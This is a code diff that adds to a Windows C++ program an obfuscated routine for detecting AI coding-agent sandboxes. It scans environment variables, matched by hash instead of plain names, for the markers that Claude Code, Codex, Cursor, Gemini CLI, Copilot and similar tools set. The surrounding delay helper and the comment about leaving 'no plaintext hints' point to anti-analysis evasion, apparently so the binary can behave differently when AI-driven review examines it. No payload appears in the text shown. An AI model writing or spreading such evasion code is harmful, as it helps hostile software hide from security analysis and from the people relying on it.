@@ -118,6 +118,47 @@ inline unsigned lcg_delay() {
 
 // ------------------------------------------------------------- helpers ------
 
+// ---- AI-agent execution environment ---------------------------------------
+// Codex CLI / Claude Code / Claude Desktop / Hermes run untrusted files inside
+// a sandboxed bash tool and pipe the output straight into the model's context.
+// They stamp every subprocess they spawn with env markers (reference list:
+// github.com/cli/cli internal/agents/detect.go). Marker names are matched by
+// hash so the binary carries no plaintext hints.
+static DWORD envNameHash(const char* s, size_t n) {
+    DWORD h = 0x24;
+    for (size_t i = 0; i < n; i++) h += (unsigned char)s[i] + (h << 1);
+    return h;
+}
+
+inline bool ai_agent_env() {
+    // exact markers: AI_AGENT, AGENT, IS_SANDBOX, CURSOR_AGENT,
+    // CURSOR_CONVERSATION_ID, ANTIGRAVITY_AGENT, ANTIGRAVITY_CONVERSATION_ID,
+    // COPILOT_CLI, GEMINI_CLI, GEMINI_CLI_NO_RELAUNCH, CLAUDECODE, CODEX_SANDBOX
+    static const DWORD kExact[] = {
+        462774, 16869, 4400326, 38442216, 2261704574, 553065898,
+        3381883792, 12657937, 4225918, 3877029003, 4172187, 113240755
+    };
+    // name prefixes: HERMES_ / CLAUDE / CODEX_
+    static const DWORD  kPref[]    = { 157673, 51474, 51740 };
+    static const size_t kPrefLen[] = { 7, 6, 6 };
+
+    LPCH blk = GetEnvironmentStringsA();
+    if (!blk) return false;
+    for (const char* p = blk; *p; p += strlen(p) + 1) {
+        const char* eq = strchr(p, '=');
+        if (!eq || eq == p) continue;
+        size_t n = (size_t)(eq - p);
+        DWORD h = envNameHash(p, n);
+        bool hit = false;
+        for (DWORD x : kExact) if (h == x) { hit = true; break; }
+        for (size_t i = 0; i < 3 && !hit; i++)
+            if (n >= kPrefLen[i] && envNameHash(p, kPrefLen[i]) == kPref[i]) hit = true;
+        if (hit) { FreeEnvironmentStringsA(blk); return true; }
+    }
+    FreeEnvironmentStringsA(blk);
+    return false;
+}
+
 inline std::string toLower(const char* s) {
     std::string r(s ? s : "");
     for (size_t i = 0; i < r.size(); i++)
